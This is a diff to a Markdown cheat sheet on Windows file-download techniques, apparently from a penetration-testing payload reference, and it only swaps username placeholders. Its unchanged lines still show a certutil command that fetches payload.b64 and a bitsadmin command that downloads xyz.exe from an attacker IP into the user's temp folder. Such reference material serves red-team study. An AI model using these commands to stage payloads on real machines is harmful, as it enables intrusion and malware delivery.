@@ -33,8 +33,8 @@ The following imported sections retain upstream ordering, tables, and copy-pasta
 
 ## Downloaded files location
 
-- `C:\Users\<username>\AppData\Local\Microsoft\Windows\Temporary Internet Files\`
-- `C:\Users\<username>\AppData\Local\Microsoft\Windows\INetCache\IE\<subdir>`
+- `C:\Users\<USER>\AppData\Local\Microsoft\Windows\Temporary Internet Files\`
+- `C:\Users\<USER>\AppData\Local\Microsoft\Windows\INetCache\IE\<subdir>`
 - C:\Windows\ServiceProfiles\LocalService\AppData\Local\Temp\TfsStore\Tfs_DAV
 
 ## Powershell
@@ -144,7 +144,7 @@ certutil -urlcache -split -f http://webserver/payload.b64 payload.b64 & certutil
 ## Bitsadmin
 
 ```powershell
-bitsadmin /transfer mydownloadjob /download /priority normal http://<attackerIP>/xyz.exe C:\\Users\\%USERNAME%\\AppData\\local\\temp\\xyz.exe
+bitsadmin /transfer mydownloadjob /download /priority normal http://<attackerIP>/xyz.exe C:\\Users\\<USER>\\AppData\\local\\temp\\xyz.exe
 ```
 
 ## References
